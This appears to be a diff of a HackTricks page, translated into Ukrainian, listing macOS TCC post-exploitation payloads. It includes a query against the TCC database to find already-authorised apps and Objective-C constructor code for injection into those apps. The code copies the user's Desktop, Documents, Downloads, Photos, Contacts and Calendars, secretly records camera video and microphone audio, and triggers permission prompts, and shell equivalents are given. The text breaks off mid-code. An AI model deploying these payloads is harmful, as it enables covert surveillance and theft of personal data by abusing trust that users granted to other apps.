@@ -1,35 +1,38 @@
-# macOS TCC Payloads
+# <span class="translation-source-anchor" id="macos-tcc-payloads"></span>Корисні навантаження TCC у macOS
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
 > [!TIP]
-> Рішення TCC пов'язані з **ідентичністю процесу**, який запитує ресурс. Під час post-exploitation зазвичай потрібно **inject ці payloads у вже схвалений застосунок** (або іншим чином виконати їх у контексті його bundle / підпису), а не запускати новий helper, який спричинить власний prompt.
+> Рішення TCC прив’язані до **ідентичності процесу**, який запитує доступ до ресурсу. Після експлуатації зазвичай прагнуть **впровадити ці корисні навантаження в уже схвалену програму** (або в інший спосіб виконати їх у контексті її пакета / підпису), а не запускати нову допоміжну програму, яка викличе власний запит дозволу.
 >
-> Для **Screen Recording**, **Input Monitoring** і **synthetic input** сучасна macOS також надає явні preflight / request APIs, як-от `CGPreflightScreenCaptureAccess`, `CGRequestScreenCaptureAccess`, `CGRequestListenEventAccess` і `CGRequestPostEventAccess`.
+> Для **запису екрана**, **моніторингу введення** та **синтетичного введення** сучасна macOS також надає явні API для попередньої перевірки / запиту дозволу, як-от `CGPreflightScreenCaptureAccess`, `CGRequestScreenCaptureAccess`, `CGRequestListenEventAccess` і `CGRequestPostEventAccess`.
 
 > [!WARNING]
-> Це й надалі дуже реалістичний шлях атаки: нещодавні дослідження крадіжки дозволів у macOS-застосунках Microsoft показали, що **слабка library validation / plugin loading** може дозволити зловмиснику повторно використати вже надані застосунку-жертві дозволи TCC на **камеру**, **мікрофон** та інші ресурси без повторного prompt.<sup>[[1]](#references)</sup>
+> Цей шлях атаки досі цілком реалістичний: нещодавні дослідження викрадення дозволів у програмах Microsoft для macOS показали, що **слабка перевірка бібліотек / завантаження плагінів** може дозволити зловмиснику повторно використовувати вже надані цільовій програмі дозволи TCC на **камеру**, **мікрофон** та інші ресурси без повторного запиту.<sup>[[1]](#references)</sup>
 
-## Швидкий triage перед використанням payload
+## <span class="translation-source-anchor" id="швидкий-triage-перед-використанням-payload"></span><span class="translation-source-anchor" id="quick-triage-before-using-a-payload"></span>Швидке сортування перед використанням корисного навантаження
 
-Нещодавні дослідження крадіжки дозволів і надалі підтверджують той самий workflow: спочатку знайдіть застосунок, який уже має потрібний вам дозвіл TCC, а потім перевірте, чи є він реалістичною ціллю для injection.<sup>[[1]](#references)</sup>
+Нещодавні дослідження викрадення дозволів знову підтверджують той самий порядок дій: спочатку знайдіть програму, яка вже має потрібний вам дозвіл TCC, а потім перевірте, чи є вона реалістичною ціллю для впровадження.<sup>[[1]](#references)</sup>
+
 ```bash
 sqlite3 "$HOME/Library/Application Support/com.apple.TCC/TCC.db" \
-"select service, client from access where auth_value=2 and service in ('kTCCServiceCamera','kTCCServiceMicrophone','kTCCServiceScreenCapture','kTCCServiceAccessibility') order by service, client;"
+  "select service, client from access where auth_value=2 and service in ('kTCCServiceCamera','kTCCServiceMicrophone','kTCCServiceScreenCapture','kTCCServiceAccessibility') order by service, client;"
 
 codesign -d --entitlements :- /Applications/Target.app 2>/dev/null | \
-egrep 'disable-library-validation|allow-dyld-environment-variables'
+  egrep 'disable-library-validation|allow-dyld-environment-variables'
 ```
-Якщо ціль також завантажує plug-ins / frameworks, контрольовані attacker, ці payloads стають набагато цікавішими. Щоб ознайомитися з ширшими ідеями post-exploitation після проникнення всередину вже схваленого процесу, перегляньте [цю пов’язану сторінку](macos-tcc-credential-and-data-theft.md).
 
-### Робочий стіл
+Якщо ціль також завантажує плагіни / фреймворки, контрольовані зловмисником, ці корисні навантаження стають значно цікавішими. Щоб дізнатися більше про ідеї подальшої експлуатації після проникнення у вже авторизований процес, перегляньте [цю пов’язану сторінку](macos-tcc-credential-and-data-theft.md).
 
-- **Entitlement**: Відсутній
+### <span class="translation-source-anchor" id="desktop"></span>Робочий стіл
+
+- **Entitlement**: Немає
 - **TCC**: kTCCServiceSystemPolicyDesktopFolder
 
 {{#tabs}}
 {{#tab name="ObjetiveC"}}
-Скопіювати `$HOME/Desktop` до `/tmp/desktop`.
+Скопіюйте `$HOME/Desktop` до `/tmp/desktop`.
+
 ```objectivec
 #include <syslog.h>
 #include <stdio.h>
@@ -42,43 +45,47 @@ egrep 'disable-library-validation|allow-dyld-environment-variables'
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
-NSFileManager *fileManager = [NSFileManager defaultManager];
-NSError *error = nil;
+    NSFileManager *fileManager = [NSFileManager defaultManager];
+    NSError *error = nil;
 
-// Get the path to the user's Pictures folder
-NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Desktop"];
-NSString *tmpPhotosPath = @"/tmp/desktop";
+    // Get the path to the user's Pictures folder
+    NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Desktop"];
+    NSString *tmpPhotosPath = @"/tmp/desktop";
 
-// Copy the contents recursively
-if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
-NSLog(@"Error copying items: %@", error);
-}
+    // Copy the contents recursively
+    if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
+        NSLog(@"Error copying items: %@", error);
+    }
 
-NSLog(@"Copy completed successfully.", error);
+    NSLog(@"Copy completed successfully.", error);
 
-fclose(stderr); // Close the file stream
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
 Скопіюйте `$HOME/Desktop` до `/tmp/desktop`.
+
 ```bash
 cp -r "$HOME/Desktop" "/tmp/desktop"
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### Документи
+### <span class="translation-source-anchor" id="documents"></span>Документи
 
-- **Entitlement**: None
+- **Право доступу**: None
 - **TCC**: `kTCCServiceSystemPolicyDocumentsFolder`
 
 {{#tabs}}
 {{#tab name="ObjetiveC"}}
-Скопіювати `$HOME/Documents` до `/tmp/documents`.
+Скопіюйте `$HOME/Documents` до `/tmp/documents`.
+
 ```objectivec
 #include <syslog.h>
 #include <stdio.h>
@@ -91,43 +98,47 @@ cp -r "$HOME/Desktop" "/tmp/desktop"
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
-NSFileManager *fileManager = [NSFileManager defaultManager];
-NSError *error = nil;
+    NSFileManager *fileManager = [NSFileManager defaultManager];
+    NSError *error = nil;
 
-// Get the path to the user's Pictures folder
-NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
-NSString *tmpPhotosPath = @"/tmp/documents";
+    // Get the path to the user's Pictures folder
+    NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
+    NSString *tmpPhotosPath = @"/tmp/documents";
 
-// Copy the contents recursively
-if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
-NSLog(@"Error copying items: %@", error);
-}
+    // Copy the contents recursively
+    if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
+        NSLog(@"Error copying items: %@", error);
+    }
 
-NSLog(@"Copy completed successfully.", error);
+    NSLog(@"Copy completed successfully.", error);
 
-fclose(stderr); // Close the file stream
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
-Скопіювати `$HOME/`Documents до `/tmp/documents`.
+Скопіюйте `$HOME/`Documents до `/tmp/documents`.
+
 ```bash
 cp -r "$HOME/Documents" "/tmp/documents"
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### Завантаження
+### <span class="translation-source-anchor" id="downloads"></span>Завантаження
 
 - **Entitlement**: Немає
 - **TCC**: `kTCCServiceSystemPolicyDownloadsFolder`
 
 {{#tabs}}
 {{#tab name="ObjetiveC"}}
-Скопіювати `$HOME/Downloads` до `/tmp/downloads`.
+Скопіюйте `$HOME/Downloads` до `/tmp/downloads`.
+
 ```objectivec
 #include <syslog.h>
 #include <stdio.h>
@@ -140,43 +151,47 @@ cp -r "$HOME/Documents" "/tmp/documents"
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
-NSFileManager *fileManager = [NSFileManager defaultManager];
-NSError *error = nil;
+    NSFileManager *fileManager = [NSFileManager defaultManager];
+    NSError *error = nil;
 
-// Get the path to the user's Pictures folder
-NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Downloads"];
-NSString *tmpPhotosPath = @"/tmp/downloads";
+    // Get the path to the user's Pictures folder
+    NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Downloads"];
+    NSString *tmpPhotosPath = @"/tmp/downloads";
 
-// Copy the contents recursively
-if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
-NSLog(@"Error copying items: %@", error);
-}
+    // Copy the contents recursively
+    if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
+        NSLog(@"Error copying items: %@", error);
+    }
 
-NSLog(@"Copy completed successfully.", error);
+    NSLog(@"Copy completed successfully.", error);
 
-fclose(stderr); // Close the file stream
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
 Скопіюйте `$HOME/Downloads` до `/tmp/downloads`.
+
 ```bash
 cp -r "$HOME/Downloads" "/tmp/downloads"
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### Бібліотека Photos
+### <span class="translation-source-anchor" id="бібліотека-photos"></span><span class="translation-source-anchor" id="photos-library"></span>Бібліотека «Фото»
 
-- **Entitlement**: `com.apple.security.personal-information.photos-library`
+- **Право доступу**: `com.apple.security.personal-information.photos-library`
 - **TCC**: `kTCCServicePhotos`
 
 {{#tabs}}
 {{#tab name="ObjetiveC"}}
 Скопіюйте `$HOME/Pictures/Photos Library.photoslibrary` до `/tmp/photos`.
+
 ```objectivec
 #include <syslog.h>
 #include <stdio.h>
@@ -189,43 +204,47 @@ cp -r "$HOME/Downloads" "/tmp/downloads"
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
-NSFileManager *fileManager = [NSFileManager defaultManager];
-NSError *error = nil;
+    NSFileManager *fileManager = [NSFileManager defaultManager];
+    NSError *error = nil;
 
-// Get the path to the user's Pictures folder
-NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Pictures/Photos Library.photoslibrary"];
-NSString *tmpPhotosPath = @"/tmp/photos";
+    // Get the path to the user's Pictures folder
+    NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Pictures/Photos Library.photoslibrary"];
+    NSString *tmpPhotosPath = @"/tmp/photos";
 
-// Copy the contents recursively
-if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
-NSLog(@"Error copying items: %@", error);
-}
+    // Copy the contents recursively
+    if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
+        NSLog(@"Error copying items: %@", error);
+    }
 
-NSLog(@"Copy completed successfully.", error);
+    NSLog(@"Copy completed successfully.", error);
 
-fclose(stderr); // Close the file stream
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
 Скопіюйте `$HOME/Pictures/Photos Library.photoslibrary` до `/tmp/photos`.
+
 ```bash
 cp -r "$HOME/Pictures/Photos Library.photoslibrary" "/tmp/photos"
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### Контакти
+### <span class="translation-source-anchor" id="contacts"></span>Контакти
 
 - **Entitlement**: `com.apple.security.personal-information.addressbook`
 - **TCC**: `kTCCServiceAddressBook`
 
 {{#tabs}}
 {{#tab name="ObjetiveC"}}
-Скопіювати `$HOME/Library/Application Support/AddressBook` до `/tmp/contacts`.
+Скопіюйте `$HOME/Library/Application Support/AddressBook` до `/tmp/contacts`.
+
 ```objectivec
 #include <syslog.h>
 #include <stdio.h>
@@ -238,43 +257,47 @@ cp -r "$HOME/Pictures/Photos Library.photoslibrary" "/tmp/photos"
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
-NSFileManager *fileManager = [NSFileManager defaultManager];
-NSError *error = nil;
+    NSFileManager *fileManager = [NSFileManager defaultManager];
+    NSError *error = nil;
 
-// Get the path to the user's Pictures folder
-NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Library/Application Support/AddressBook"];
-NSString *tmpPhotosPath = @"/tmp/contacts";
+    // Get the path to the user's Pictures folder
+    NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Library/Application Support/AddressBook"];
+    NSString *tmpPhotosPath = @"/tmp/contacts";
 
-// Copy the contents recursively
-if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
-NSLog(@"Error copying items: %@", error);
-}
+    // Copy the contents recursively
+    if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
+        NSLog(@"Error copying items: %@", error);
+    }
 
-NSLog(@"Copy completed successfully.", error);
+    NSLog(@"Copy completed successfully.", error);
 
-fclose(stderr); // Close the file stream
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
 Скопіюйте `$HOME/Library/Application Support/AddressBook` до `/tmp/contacts`.
+
 ```bash
 cp -r "$HOME/Library/Application Support/AddressBook" "/tmp/contacts"
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### Календар
+### <span class="translation-source-anchor" id="calendar"></span>Календар
 
-- **Entitlement**: `com.apple.security.personal-information.calendars`
+- **Право**: `com.apple.security.personal-information.calendars`
 - **TCC**: `kTCCServiceCalendar`
 
 {{#tabs}}
 {{#tab name="ObjectiveC"}}
 Скопіюйте `$HOME/Library/Calendars` до `/tmp/calendars`.
+
 ```objectivec
 #include <syslog.h>
 #include <stdio.h>
@@ -287,43 +310,47 @@ cp -r "$HOME/Library/Application Support/AddressBook" "/tmp/contacts"
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
-NSFileManager *fileManager = [NSFileManager defaultManager];
-NSError *error = nil;
+    NSFileManager *fileManager = [NSFileManager defaultManager];
+    NSError *error = nil;
 
-// Get the path to the user's Pictures folder
-NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Library/Calendars/"];
-NSString *tmpPhotosPath = @"/tmp/calendars";
+    // Get the path to the user's Pictures folder
+    NSString *picturesPath = [NSHomeDirectory() stringByAppendingPathComponent:@"Library/Calendars/"];
+    NSString *tmpPhotosPath = @"/tmp/calendars";
 
-// Copy the contents recursively
-if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
-NSLog(@"Error copying items: %@", error);
-}
+    // Copy the contents recursively
+    if (![fileManager copyItemAtPath:picturesPath toPath:tmpPhotosPath error:&error]) {
+        NSLog(@"Error copying items: %@", error);
+    }
 
-NSLog(@"Copy completed successfully.", error);
+    NSLog(@"Copy completed successfully.", error);
 
-fclose(stderr); // Close the file stream
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
 Скопіюйте `$HOME/Library/Calendars` до `/tmp/calendars`.
+
 ```bash
 cp -r "$HOME/Library/Calendars" "/tmp/calendars"
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### Camera
+### <span class="translation-source-anchor" id="camera"></span>Камера
 
-- **Entitlement**: `com.apple.security.device.camera`
+- **Право доступу**: `com.apple.security.device.camera`
 - **TCC**: `kTCCServiceCamera`
 
 {{#tabs}}
 {{#tab name="ObjetiveC - Record"}}
-Record a 3s video and save it in **`/tmp/recording.mov`**<sup>[[5]](#references)</sup>
+Записати відео тривалістю 3 секунди та зберегти його в **`/tmp/recording.mov`**<sup>[[5]](#references)</sup>
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <AVFoundation/AVFoundation.h>
@@ -340,69 +367,71 @@ Record a 3s video and save it in **`/tmp/recording.mov`**<sup>[[5]](#references)
 @end
 @implementation VideoRecorder
 - (instancetype)init {
-self = [super init];
-if (self) {
-[self setupCaptureSession];
-}
-return self;
+    self = [super init];
+    if (self) {
+        [self setupCaptureSession];
+    }
+    return self;
 }
 - (void)setupCaptureSession {
-self.captureSession = [[AVCaptureSession alloc] init];
-self.captureSession.sessionPreset = AVCaptureSessionPresetHigh;
-AVCaptureDevice *videoDevice = [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeVideo];
-NSError *error;
-self.videoDeviceInput = [[AVCaptureDeviceInput alloc] initWithDevice:videoDevice error:&error];
-if (error) {
-NSLog(@"Error setting up video device input: %@", [error localizedDescription]);
-return;
-}
-if ([self.captureSession canAddInput:self.videoDeviceInput]) {
-[self.captureSession addInput:self.videoDeviceInput];
-}
-self.movieFileOutput = [[AVCaptureMovieFileOutput alloc] init];
-if ([self.captureSession canAddOutput:self.movieFileOutput]) {
-[self.captureSession addOutput:self.movieFileOutput];
-}
+    self.captureSession = [[AVCaptureSession alloc] init];
+    self.captureSession.sessionPreset = AVCaptureSessionPresetHigh;
+    AVCaptureDevice *videoDevice = [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeVideo];
+    NSError *error;
+    self.videoDeviceInput = [[AVCaptureDeviceInput alloc] initWithDevice:videoDevice error:&error];
+    if (error) {
+        NSLog(@"Error setting up video device input: %@", [error localizedDescription]);
+        return;
+    }
+    if ([self.captureSession canAddInput:self.videoDeviceInput]) {
+        [self.captureSession addInput:self.videoDeviceInput];
+    }
+    self.movieFileOutput = [[AVCaptureMovieFileOutput alloc] init];
+    if ([self.captureSession canAddOutput:self.movieFileOutput]) {
+        [self.captureSession addOutput:self.movieFileOutput];
+    }
 }
 - (void)startRecording {
-[self.captureSession startRunning];
-NSString *outputFilePath = @"/tmp/recording.mov";
-NSURL *outputFileURL = [NSURL fileURLWithPath:outputFilePath];
-[self.movieFileOutput startRecordingToOutputFileURL:outputFileURL recordingDelegate:self];
-NSLog(@"Recording started");
+    [self.captureSession startRunning];
+    NSString *outputFilePath = @"/tmp/recording.mov";
+    NSURL *outputFileURL = [NSURL fileURLWithPath:outputFilePath];
+    [self.movieFileOutput startRecordingToOutputFileURL:outputFileURL recordingDelegate:self];
+    NSLog(@"Recording started");
 }
 - (void)stopRecording {
-[self.movieFileOutput stopRecording];
-[self.captureSession stopRunning];
-NSLog(@"Recording stopped");
+    [self.movieFileOutput stopRecording];
+    [self.captureSession stopRunning];
+    NSLog(@"Recording stopped");
 }
 #pragma mark - AVCaptureFileOutputRecordingDelegate
 - (void)captureOutput:(AVCaptureFileOutput *)captureOutput
 didFinishRecordingToOutputFileAtURL:(NSURL *)outputFileURL
-fromConnections:(NSArray<AVCaptureConnection *> *)connections
-error:(NSError *)error {
-if (error) {
-NSLog(@"Recording failed: %@", [error localizedDescription]);
-} else {
-NSLog(@"Recording finished successfully. Saved to %@", outputFileURL.path);
-}
+      fromConnections:(NSArray<AVCaptureConnection *> *)connections
+                error:(NSError *)error {
+    if (error) {
+        NSLog(@"Recording failed: %@", [error localizedDescription]);
+    } else {
+        NSLog(@"Recording finished successfully. Saved to %@", outputFileURL.path);
+    }
 }
 @end
 __attribute__((constructor))
 static void myconstructor(int argc, const char **argv) {
-freopen("/tmp/logs.txt", "a", stderr);
-VideoRecorder *videoRecorder = [[VideoRecorder alloc] init];
-[videoRecorder startRecording];
-[NSThread sleepForTimeInterval:3.0];
-[videoRecorder stopRecording];
-[[NSRunLoop currentRunLoop] runUntilDate:[NSDate dateWithTimeIntervalSinceNow:3.0]];
-fclose(stderr); // Close the file stream
+    freopen("/tmp/logs.txt", "a", stderr);
+    VideoRecorder *videoRecorder = [[VideoRecorder alloc] init];
+    [videoRecorder startRecording];
+    [NSThread sleepForTimeInterval:3.0];
+    [videoRecorder stopRecording];
+    [[NSRunLoop currentRunLoop] runUntilDate:[NSDate dateWithTimeIntervalSinceNow:3.0]];
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="ObjectiveC - Check"}}
 Перевірте, чи має програма доступ до камери.<sup>[[5]](#references)</sup>
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <AVFoundation/AVFoundation.h>
@@ -415,60 +444,66 @@ fclose(stderr); // Close the file stream
 @end
 @implementation CameraAccessChecker
 + (BOOL)hasCameraAccess {
-AVAuthorizationStatus status = [AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeVideo];
-if (status == AVAuthorizationStatusAuthorized) {
-NSLog(@"[+] Access to camera granted.");
-return YES;
-} else {
-NSLog(@"[-] Access to camera denied.");
-return NO;
-}
+    AVAuthorizationStatus status = [AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeVideo];
+    if (status == AVAuthorizationStatusAuthorized) {
+        NSLog(@"[+] Access to camera granted.");
+        return YES;
+    } else {
+        NSLog(@"[-] Access to camera denied.");
+        return NO;
+    }
 }
 @end
 __attribute__((constructor))
 static void telegram(int argc, const char **argv) {
-freopen("/tmp/logs.txt", "a", stderr);
-[CameraAccessChecker hasCameraAccess];
-fclose(stderr); // Close the file stream
+    freopen("/tmp/logs.txt", "a", stderr);
+    [CameraAccessChecker hasCameraAccess];
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="ObjectiveC - Prompt"}}
-Викликати запит камери, якщо поточний процес усе ще має статус `NotDetermined`.<sup>[[3]](#references)</sup>
+Викличте запит щодо доступу до камери, якщо поточний процес усе ще має стан `NotDetermined`.<sup>[[3]](#references)</sup>
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <AVFoundation/AVFoundation.h>
 #import <dispatch/dispatch.h>
 __attribute__((constructor))
 static void camprompt(int argc, const char **argv) {
-if ([AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeVideo] != AVAuthorizationStatusNotDetermined) return;
-dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-[AVCaptureDevice requestAccessForMediaType:AVMediaTypeVideo completionHandler:^(BOOL granted) {
-NSLog(@"Camera prompt result: %@", granted ? @"granted" : @"denied");
-dispatch_semaphore_signal(sem);
-}];
-dispatch_semaphore_wait(sem, DISPATCH_TIME_FOREVER);
+    if ([AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeVideo] != AVAuthorizationStatusNotDetermined) return;
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    [AVCaptureDevice requestAccessForMediaType:AVMediaTypeVideo completionHandler:^(BOOL granted) {
+        NSLog(@"Camera prompt result: %@", granted ? @"granted" : @"denied");
+        dispatch_semaphore_signal(sem);
+    }];
+    dispatch_semaphore_wait(sem, DISPATCH_TIME_FOREVER);
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
-Зробити фото камерою
+Зробіть фото за допомогою камери
+
 ```bash
 ffmpeg -framerate 30 -f avfoundation -i "0" -frames:v 1 /tmp/capture.jpg
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### Мікрофон
+### <span class="translation-source-anchor" id="microphone"></span>Мікрофон
 
-- **Entitlement**: **com.apple.security.device.audio-input**
+- **Право доступу**: **com.apple.security.device.audio-input**
 - **TCC**: `kTCCServiceMicrophone`
 
 {{#tabs}}
 {{#tab name="ObjetiveC - Record"}}
-Записати 5 секунд аудіо та зберегти його в `/tmp/recording.m4a`<sup>[[6]](#references)</sup>.
+Записати 5 с аудіо та зберегти його в `/tmp/recording.m4a`<sup>[[6]](#references)</sup>
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <AVFoundation/AVFoundation.h>
@@ -490,63 +525,63 @@ ffmpeg -framerate 30 -f avfoundation -i "0" -frames:v 1 /tmp/capture.jpg
 @implementation AudioRecorder
 
 - (instancetype)init {
-self = [super init];
-if (self) {
-[self setupCaptureSession];
-}
-return self;
+    self = [super init];
+    if (self) {
+        [self setupCaptureSession];
+    }
+    return self;
 }
 
 - (void)setupCaptureSession {
-self.captureSession = [[AVCaptureSession alloc] init];
-self.captureSession.sessionPreset = AVCaptureSessionPresetHigh;
+    self.captureSession = [[AVCaptureSession alloc] init];
+    self.captureSession.sessionPreset = AVCaptureSessionPresetHigh;
 
-AVCaptureDevice *audioDevice = [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeAudio];
-NSError *error;
-self.audioDeviceInput = [[AVCaptureDeviceInput alloc] initWithDevice:audioDevice error:&error];
+    AVCaptureDevice *audioDevice = [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeAudio];
+    NSError *error;
+    self.audioDeviceInput = [[AVCaptureDeviceInput alloc] initWithDevice:audioDevice error:&error];
 
-if (error) {
-NSLog(@"Error setting up audio device input: %@", [error localizedDescription]);
-return;
-}
+    if (error) {
+        NSLog(@"Error setting up audio device input: %@", [error localizedDescription]);
+        return;
+    }
 
-if ([self.captureSession canAddInput:self.audioDeviceInput]) {
-[self.captureSession addInput:self.audioDeviceInput];
-}
+    if ([self.captureSession canAddInput:self.audioDeviceInput]) {
+        [self.captureSession addInput:self.audioDeviceInput];
+    }
 
-self.audioFileOutput = [[AVCaptureMovieFileOutput alloc] init];
+    self.audioFileOutput = [[AVCaptureMovieFileOutput alloc] init];
 
-if ([self.captureSession canAddOutput:self.audioFileOutput]) {
-[self.captureSession addOutput:self.audioFileOutput];
-}
+    if ([self.captureSession canAddOutput:self.audioFileOutput]) {
+        [self.captureSession addOutput:self.audioFileOutput];
+    }
 }
 
 - (void)startRecording {
-[self.captureSession startRunning];
-NSString *outputFilePath = [NSTemporaryDirectory() stringByAppendingPathComponent:@"recording.m4a"];
-NSURL *outputFileURL = [NSURL fileURLWithPath:outputFilePath];
-[self.audioFileOutput startRecordingToOutputFileURL:outputFileURL recordingDelegate:self];
-NSLog(@"Recording started");
+    [self.captureSession startRunning];
+    NSString *outputFilePath = [NSTemporaryDirectory() stringByAppendingPathComponent:@"recording.m4a"];
+    NSURL *outputFileURL = [NSURL fileURLWithPath:outputFilePath];
+    [self.audioFileOutput startRecordingToOutputFileURL:outputFileURL recordingDelegate:self];
+    NSLog(@"Recording started");
 }
 
 - (void)stopRecording {
-[self.audioFileOutput stopRecording];
-[self.captureSession stopRunning];
-NSLog(@"Recording stopped");
+    [self.audioFileOutput stopRecording];
+    [self.captureSession stopRunning];
+    NSLog(@"Recording stopped");
 }
 
 #pragma mark - AVCaptureFileOutputRecordingDelegate
 
 - (void)captureOutput:(AVCaptureFileOutput *)captureOutput
 didFinishRecordingToOutputFileAtURL:(NSURL *)outputFileURL
-fromConnections:(NSArray<AVCaptureConnection *> *)connections
-error:(NSError *)error {
-if (error) {
-NSLog(@"Recording failed: %@", [error localizedDescription]);
-} else {
-NSLog(@"Recording finished successfully. Saved to %@", outputFileURL.path);
-}
-NSLog(@"Saved to %@", outputFileURL.path);
+      fromConnections:(NSArray<AVCaptureConnection *> *)connections
+                error:(NSError *)error {
+    if (error) {
+        NSLog(@"Recording failed: %@", [error localizedDescription]);
+    } else {
+        NSLog(@"Recording finished successfully. Saved to %@", outputFileURL.path);
+    }
+    NSLog(@"Saved to %@", outputFileURL.path);
 }
 
 @end
@@ -554,21 +589,23 @@ NSLog(@"Saved to %@", outputFileURL.path);
 __attribute__((constructor))
 static void myconstructor(int argc, const char **argv) {
 
-freopen("/tmp/logs.txt", "a", stderr);
-AudioRecorder *audioRecorder = [[AudioRecorder alloc] init];
+    freopen("/tmp/logs.txt", "a", stderr);
+    AudioRecorder *audioRecorder = [[AudioRecorder alloc] init];
 
-[audioRecorder startRecording];
-[NSThread sleepForTimeInterval:5.0];
-[audioRecorder stopRecording];
+    [audioRecorder startRecording];
+    [NSThread sleepForTimeInterval:5.0];
+    [audioRecorder stopRecording];
 
-[[NSRunLoop currentRunLoop] runUntilDate:[NSDate dateWithTimeIntervalSinceNow:1.0]];
-fclose(stderr); // Close the file stream
+    [[NSRunLoop currentRunLoop] runUntilDate:[NSDate dateWithTimeIntervalSinceNow:1.0]];
+    fclose(stderr); // Close the file stream
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="ObjectiveC - Check"}}
 Перевірте, чи має застосунок доступ до мікрофона.<sup>[[5]](#references)</sup>
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <AVFoundation/AVFoundation.h>
@@ -581,62 +618,68 @@ fclose(stderr); // Close the file stream
 @end
 @implementation MicrophoneAccessChecker
 + (BOOL)hasMicrophoneAccess {
-AVAuthorizationStatus status = [AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeAudio];
-if (status == AVAuthorizationStatusAuthorized) {
-NSLog(@"[+] Access to microphone granted.");
-return YES;
-} else {
-NSLog(@"[-] Access to microphone denied.");
-return NO;
-}
+    AVAuthorizationStatus status = [AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeAudio];
+    if (status == AVAuthorizationStatusAuthorized) {
+        NSLog(@"[+] Access to microphone granted.");
+        return YES;
+    } else {
